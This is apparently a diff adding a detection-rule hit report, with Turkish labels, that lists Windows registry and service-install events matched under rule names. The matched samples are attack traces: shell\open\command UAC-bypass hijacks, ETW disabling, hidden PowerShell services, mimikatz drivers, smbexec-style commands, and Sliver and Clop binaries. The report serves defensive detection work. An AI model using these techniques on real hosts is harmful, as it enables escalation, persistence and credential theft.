+      1 klasor: setvalue | c:\intel\build\lb3.exe | hklm\software\microsoft\windows\currentversion\winevt\channels\microsoft-windows-wmpnssui/diagn | o:bag:syd:(a;;0x1;;;sy)(a;;0x5;;;ba)(a;;0x1;;;la)
+      1 klasor: setvalue | c:\intel\build\lb3.exe | hklm\software\microsoft\windows\currentversion\winevt\channels\microsoft-windows-wmpnss-service | o:bag:syd:(a;;0x1;;;sy)(a;;0x5;;;ba)(a;;0x1;;;la)
+
+Registry bagimsiz kume  2 | davranis  16 | klasor  2 | registry_set_install_root_or_ca_certificat [medium]
+      1 klasor: setvalue | c:\users\<u>\downloads\sigcheck\sigcheck64.exe | hklm\software\microsoft\systemcertificates\root\certificates\a<n>a<n>f0d93d<n>ccaf37e7fe20a8b<n | binary data
+      1 klasor: setvalue | c:\windows\system32\wbem\wmiprvse.exe | hklm\software\microsoft\systemcertificates\root\certificates\1f3d38f<n>f<n>be92b87cf83e40e<n>\b | binary data
+      1 klasor: setvalue | c:\windows\sysmon64.exe | hklm\software\microsoft\systemcertificates\authroot\certificates\02faf3e<n>df5e45b<n>\blob | binary data
+      1 klasor: setvalue | c:\windows\system32\svchost.exe | hklm\software\microsoft\systemcertificates\authroot\certificates\02faf3e<n>df5e45b<n>\blob | binary data
+      1 klasor: setvalue | c:\users\<u>\downloads\sigcheck\sigcheck64.exe | hku\<sid>\software\microsoft\systemcertificates\ca\certificates\3ba63a6e<n>debef9cdcf4d5af<n>a< | binary data
+
+Registry bagimsiz kume  2 | davranis   5 | klasor  2 | registry_event_shell_open_keys_manipulation [high]
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\exefile\shell\open\command\(default) | powershell.exe
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\exefile\shell\open\command\(default) | cmd.exe
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\exefile\shell\open\command\(default) | f
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hku\<sid>\ms-settings\shell\open\command\(default) | c:\windows\system32\cmd.exe
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\ms-settings\shell\open\command\(default) | c:\windows\system32\cmd.exe
+
+Registry bagimsiz kume  2 | davranis   4 | klasor  2 | registry_set_asep_reg_keys_modification_currentcontrolset [medium]
+      1 klasor: setvalue | c:\windows\winsxs\amd64_microsoft-windows-servicingstack_31bf<n>ad<n>e35_10.0.<n>.<n>_none_b1f< | hklm\system\currentcontrolset\control\securityproviders\securityproviders | credssp.dll, pwdssp.dll
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hklm\system\currentcontrolset\control\print\monitors\local port\driver | c:\atomicredteam\atomics\t<n>.<n>\src\x64\t<n>.dll
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hklm\system\currentcontrolset\control\print\monitors\local port\driver | localspl.dll
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hklm\system\currentcontrolset\control\print\monitors\art\atomic red team | c:\path\atomicredteam.dll
+
+Registry bagimsiz kume  2 | davranis   3 | klasor  2 | registry_set_dot_net_etw_tamper [high]
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hklm\software\microsoft\.netframework\etwenabled | dword (0x<n>)
+      1 klasor: setvalue | c:\windows\system32\wscript.exe | hklm\software\microsoft\.netframework\etwenabled | dword (0x<n>)
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hklm\software\microsoft\.netframework\etwenabled | dword (0x<n>)
+
+Registry bagimsiz kume  2 | davranis   2 | klasor  2 | registry_set_asep_reg_keys_modification_common [medium]
+      1 klasor: setvalue | c:\windows\regedit.exe | hklm\software\microsoft\active setup\installed components\<guid>\stubpath | "c:\temp\evil_spooler.dll"
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hku\<sid>\environment\userinitmprlogonscript | c:\windows\system32\calc.exe
+
+Registry bagimsiz kume  2 | davranis   2 | klasor  2 | registry_set_powershell_as_service [high]
+      1 klasor: setvalue | c:\windows\system32\services.exe | hklm\system\currentcontrolset\services\artservice\imagepath | c:\windows\system32\cmd.exe /c powershell.exe -nop -w hidden -command new-item -itemtype file c
+      1 klasor: setvalue | c:\windows\system32\services.exe | hklm\system\currentcontrolset\services\qbzgludy\imagepath | %%comspec%% /b /c start /b /min powershell.exe -nop -w hidden -noni -c "if([intptr]::size -eq 4
+
+Service  bagimsiz kume  3 | davranis   5 | klasor  3 | win_system_susp_service_installation_folder [medium]
+      1 klasor: btobto | %comspec% /q /c echo cd  ^> \\<n>.0.0.1\c$\__output 2^>^&1 > %temp%\execute.bat & %comspec% /q 
+      1 klasor: btobto | %comspec% /q /c echo hostname ^> \\<n>.0.0.1\c$\__output 2^>^&1 > %temp%\execute.bat & %comspec
+      1 klasor: btobto | %comspec% /q /c echo whoami ^> \\<n>.0.0.1\c$\__output 2^>^&1 > %temp%\execute.bat & %comspec% 
+      1 klasor: wceservice | c:\users\<u>\appdata\local\temp\<guid>.exe -s
+      1 klasor: bluetooth service | c:\\users\\administrator\\appdata\\roaming\\bluetooth\\bluetoothservice.exe
+
+Service  bagimsiz kume  2 | davranis  12 | klasor  2 | win_system_service_install_susp [high]
+      1 klasor: artservice | c:\windows\system32\cmd.exe /c powershell.exe -nop -w hidden -command new-item -itemtype file c
+      1 klasor: <n>bob | c:\temp\mimidrv.sys.path
+      1 klasor: 22bob | c:\temp\mimidrv.sys.path
+      1 klasor: 2bob | c:\temp\mimidrv.sys.path
+      1 klasor: bob | c:\temp\mimidrv.sys.path
+
+Service  bagimsiz kume  2 | davranis   3 | klasor  2 | win_system_service_install_uncommon [medium]
+      1 klasor: securitycenteribm | c:\users\public\clop.exe
+      1 klasor: sliver | c:\windows\temp\_yellow_po.exe ""
+      1 klasor: sliver | c:\windows\temp\ptune-up8.exe ""
+
+Service  bagimsiz kume  1 | davranis  15 | klasor  1 | win_system_mal_creddumper [high]
+      1 klasor: <n>bob | c:\temp\mimidrv.sys.path
+      1 klasor: 22bob | c:\temp\mimidrv.sys.path
+      1 klasor: 2bob | c:\temp\mimidrv.sys.path
+      1 klasor: bob | c:\temp\mimidrv.sys.path
+      1 klasor: m2 | c:\temp\mimidrv.sys
+
+Service  bagimsiz kume  1 | davranis   3 | klasor  1 | win_system_hack_smbexec [high]
+      1 klasor: btobto | %comspec% /q /c echo cd  ^> \\<n>.0.0.1\c$\__output 2^>^&1 > %temp%\execute.bat & %comspec% /q 
+      1 klasor: btobto | %comspec% /q /c echo hostname ^> \\<n>.0.0.1\c$\__output 2^>^&1 > %temp%\execute.bat & %comspec
+      1 klasor: btobto | %comspec% /q /c echo whoami ^> \\<n>.0.0.1\c$\__output 2^>^&1 > %temp%\execute.bat & %comspec% 
+
+Service  bagimsiz kume  1 | davranis   2 | klasor  1 | win_system_service_install_sliver [high]
+      1 klasor: sliver | c:\windows\temp\_yellow_po.exe ""
+      1 klasor: sliver | c:\windows\temp\ptune-up8.exe ""
+
+Service  bagimsiz kume  1 | davranis   1 | klasor  2 | win_system_service_install_sysinternals_psexec [medium]
+      2 klasor: psexesvc | %systemroot%\psexesvc.exe
+
+Service  bagimsiz kume  1 | davranis   1 | klasor  1 | win_system_krbrelayup_service_installation [high]
+      1 klasor: krbscm | "c:\users\<u>\desktop\krbrelayup.exe" system 2
+
+Service  bagimsiz kume  1 | davranis   1 | klasor  1 | win_system_powershell_script_installed_as_service [high]
+      1 klasor: artservice | c:\windows\system32\cmd.exe /c powershell.exe -nop -w hidden -command new-item -itemtype file c
+
+Service  bagimsiz kume  1 | davranis   1 | klasor  1 | win_system_service_install_hacktools [high]
+      1 klasor: wceservice | c:\users\<u>\appdata\local\temp\<guid>.exe -s
+
+Service  bagimsiz kume  1 | davranis   1 | klasor  1 | win_system_service_install_remcom [medium]
+      1 klasor: remcom service | %systemroot%\system32\remcomsvc.exe
+
+Service  bagimsiz kume  1 | davranis   1 | klasor  1 | win_system_susp_service_installation_folder_pattern [high]
+      1 klasor: maliciousservice | c:\mets.exe
+
+Service  bagimsiz kume  1 | davranis   1 | klasor  1 | win_system_susp_service_installation_script [high]
+      1 klasor: artservice | c:\windows\system32\cmd.exe /c powershell.exe -nop -w hidden -command new-item -itemtype file c
